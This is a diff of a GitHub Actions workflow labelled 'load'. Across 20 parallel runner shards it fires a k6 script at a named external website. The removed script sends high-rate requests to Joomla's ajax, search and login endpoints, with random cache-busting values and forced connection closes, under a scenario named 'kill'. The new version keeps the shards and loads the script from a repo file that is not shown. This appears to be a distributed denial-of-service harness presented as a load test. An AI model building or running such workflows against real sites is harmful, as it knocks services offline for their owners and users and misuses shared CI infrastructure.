@@ -1,11 +1,5 @@
 name: load
-on:
-  workflow_dispatch:
-    inputs:
-      rate:
-        default: '40'
-      duration:
-        default: '15m'
+on: workflow_dispatch
 
 jobs:
   fire:
@@ -16,36 +10,7 @@ jobs:
       matrix:
         shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
+      - uses: actions/checkout@v4
       - uses: grafana/setup-k6-action@v1
-      - name: script
-        run: |
-          cat > k6.js <<'EOF'
-          import http from 'k6/http';
-          const BASE = 'https://borlachschuleonline.de';
-          const rnd = n => Math.floor(Math.random() * n);
-          const close = { headers: { Connection: 'close' }, timeout: '20s', redirects: 0 };
-          export const options = {
-            discardResponseBodies: true,
-            scenarios: {
-              kill: {
-                executor: 'constant-arrival-rate',
-                rate: Number(__ENV.RATE),
-                timeUnit: '1s',
-                duration: __ENV.DUR,
-                preAllocatedVUs: 200,
-                maxVUs: 900,
-              },
-            },
-          };
-          export default function () {
-            const r = Math.random();
-            if (r < 0.5) http.get(BASE + '/index.php?option=com_ajax&format=json&x=' + Math.random(), close);
-            else if (r < 0.8) http.get(BASE + '/index.php?option=com_search&searchword=' + rnd(99999) + '&x=' + Math.random(), close);
-            else http.get(BASE + '/index.php?option=com_users&view=login&x=' + Math.random(), close);
-          }
-          EOF
-      - name: fire
-        env:
-          RATE: ${{ inputs.rate }}
-          DUR: ${{ inputs.duration }}
-        run: k6 run k6.js
+      - run: k6 version
+      - run: k6 run k6.js
